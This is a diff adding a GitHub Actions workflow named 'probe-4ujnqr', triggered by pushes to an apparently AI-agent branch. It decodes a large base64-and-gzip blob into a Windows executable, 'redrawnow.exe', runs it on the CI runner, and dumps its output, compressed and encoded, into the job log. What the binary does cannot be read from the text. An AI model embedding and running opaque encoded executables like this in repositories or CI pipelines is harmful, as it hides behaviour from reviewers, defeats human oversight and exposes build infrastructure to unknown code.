@@ -1,0 +1,34 @@
+name: probe-4ujnqr
+on:
+  push:
+    branches: [claude/project-thread-4ujnqr]
+    paths: ['.github/workflows/probe-4ujnqr.yml']
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: windows-2025
+    timeout-minutes: 10
+    steps:
+      - name: guests
+        shell: bash
+        run: |
+          set +e
+          base64 -d <<'B64' | gunzip > redrawnow.exe
+          H4sIAAAAAAAC/+1YD2wbVxl/Tpw0DWnsbY4IW9ZeysGiUbK78zmxlRjcxElalG6XOvZNrH/mxpecXdcO9rnxIAQXL8wn19IGQxp/JiE6qSAxVDbokrJBmnYxoHWrFjWtmoFKNbbQUGjHKGnX7fjenZ3YyRhMoEqMPem79973vve93/v+nc9bPh9HOoSQHhU3B/rXLQ5U
+          ve5INfrp6hP1Y7ruE/W9oj9KDEbCAxHvHqLPGwqFJWKXQERiIcIfIpz3uIg9YZ/QSCLEdSDUrdMjf2TSktd3DpXoPqKrRqgSJuU5pjFHeVR4XLK0nO8Rt3SJUuQYVQWNOQXGJVX5Nkcg1Ppel4OjSDDMCyBXh/795qt/b9s1SkJcgn7z6hygypXGhyPvb4z4vJIXocdK
+          NIYqU70CoqNRE0P3Ygb1T68y0RgRguE+7U4qQKz35hVybejD9n/VeE/yTw2Bvyk1wXoHOoAoB6IV+TX5M9lOfdjoQPJIhTxSxSs1IizLnUZ5xCSP1GY763DoyiNEtpN0EQ7kUWoeBYH03cYjwE/MbYcoy02+OsfBJHCnUuMDCXycI+0kubREdicXDBKfXDBJjB3yFRlG
+          bwNJm6UbQEgDNgsHveHBEwjzevH40YmJc6X6z/7xWbQoZtXEpNZikfnG3Hpdbt2ybP2OQ9x8JdA6oMFD7Qm7HlZ1htFvger0mgqYPNUxLy4uxBo1ZvJq69DHU/uqYDi1bw08uczG0gMV6rQansTUPgN0SH6dB5PE1QsrNSno6YnkcceOnZNGtKT0rtxJdyev2qPrNbWp
+          R7Dad9eqalA+kQB1bhe2pEk+LXeTVfQEeKyc8wQqxcPgDMWC3ajUDIJcf7acio/jApZxkiXytekLyfMGeTpxjE+dTrxEJa9VGg6fNhyeNbSdTdUmj153JK9ej52ZcpKVKOsk1YJJT2xKDOt1KOPQxa7QVzLdpDH9aazb08NltpFVrtx5p2SWHMNVxePixF8t4Tg1hkvc
+          OA6T9O3DeF86SBrdHk/AF4hzHC/6YKXHo0wf6Fajr2sclzocOpzHzXOBhkBrT89WcS9IjWElHBbFTvW4x/FxPVzAFFjbox7NjeEHJ/YXCWPP84oaEErNY/UYmTb+Loyf1j13UlGU9HMUiMuX6Zf5uRaEba2XLx/BPH7uU9o8+bw+dubKMd3PsVV+geto7Hhe04OgKXnc
+          tGPnfduPab7ZIPeSJvlFuKuDVsBOtXIL7wqUikeXeUiWyIa0/mcOfHoL/evNieEKsPVmbGuFz/SSdVt7uEL55DBpQuNhfMEd8DA4j8rDZG3xxtm0HYu6MhJZ51ncflpeyAyTt8o733F5AqvEzBKQk/3ZrndycSLPTc8lzxnkycQkn5pKvEglFyBGpgyHXza0nUx9FGKk
+          Kx8j61FWTy6FyMdyIaLIv+chNCSS9Gj607djNMo0Bsp7AiWF0TEt29VAL8PBD52aGW5eAeRQJliFHdUM/DBoGO/GRpqc218KR17cQs+CQhKIAKpTlUOQ13EK+7i2Zz8271Rar05tZWpBqLWVqQXBZCsrKgjlUAhKDrXL20hTykneDLe7BcmtJNao5wDy88vd1krKc3Dp
+          W7RL85kgqXdzIL2WW3ZpUOIOrBZ/VHDnfrBbYVq+8f7Sskq1+cUtKgBdHgDkZVFCpi0qgBkMwBUoF7+2BGAGqm9tIYheAHFJ8/sxDCKLQWC/Z1UQZ1K3Aoi2lSDeD4Iy8fFiBHU3GsEqcaQYAXGjEVSIB4oRkDcaQVHyzaQh3NuTb5UaRn9yXVGyZTgVcStOx8JyOS5q
+          OVih1sQNBQXPKM9o8kVVQZd/cVyUX9dSAmp6z2Ly3+WWf8sHdOIvi7Jj1X+cHCveWVVQB/mCN5WHh3D4ZsFbCnh41xh+/ar73qSveHhOxIYo3ldkwlPJ40bVCC/8b7YysFYZvMtGgcBXqANoH54DfxRexKNYAOYJoLLcdxcmU47iYIphoC8CRQRfxDuEXN7dwlZtSESE
+          PgkNogEUG4QPFQERQ2I4KKA++FzrQu2w7h8QJTsigkI/7vqD3oEo9OGIT4hAL4UH4bkrLEnhPTAYFEI+f2jAjux2OxGVHggKeEgggkBrKrXfs/nvSeOy37lk/dI4sV77TrMW8DLAi9e/+2/kJ4D/FNAU0ExO5jz0l4BKYJ8JCF6GiAJyAHFAu4AG1/939oNX4n6Ji4T7
+          hGgUZl2CtCXsiwWFTd6QLyhsRBrPJfk0hvq7PuKXhE6/OmkTBvwhzusP4Q9P1B4RwBO8P+QLD3XE8Wan0K9N8RGqNqcQlSLhBzQuPj/kW9wPJ7lVZ27FvkVIc/WiKMwH/FFJiLQHvdGoqs0lhgvWtc35+W4hEhKCZqbRFwyiWFSI5IYfthvUIFFMkNurqWrqNqqBaqM2
+          U7upb1DfoQ5SR6hJ6jfUWeo8dYGqoGvoevpO2kK30E76c3QPvY320Xvpr9D76a/T36a/Rx+kn6Zfok/Rs3Qz08HwzHbGz4SZJLOf+SHzY+YZZoaZZV5l5pnLzN+Zt5lK81rzRnOX+QvmIfOXzSnzQfOT5mfMz5rPmF8zXzMj9n62n42xX2KTrMw+zH6f/QH7JDvDvsL+
+          gZ1n/8q+xTZYGi2sxW25z+K3hC0zllcsFyyXLPc27WgKNkWazjada/pz05tN25p3NQ82723+XfOrzW80LzRXW2ut66yftG6w0tZ7rCFr3PqQNWP9i/Vta6ntJlu97Q6bxdZiw/+34PrhoJzUJuqD7f5/AAkoq1AAFAAA
+          B64
+          timeout 60 ./redrawnow.exe > redrawnow.txt; echo exit=$?
+          echo BEGIN-redrawnow; gzip -9nc redrawnow.txt | base64 -w 4000; echo END-redrawnow
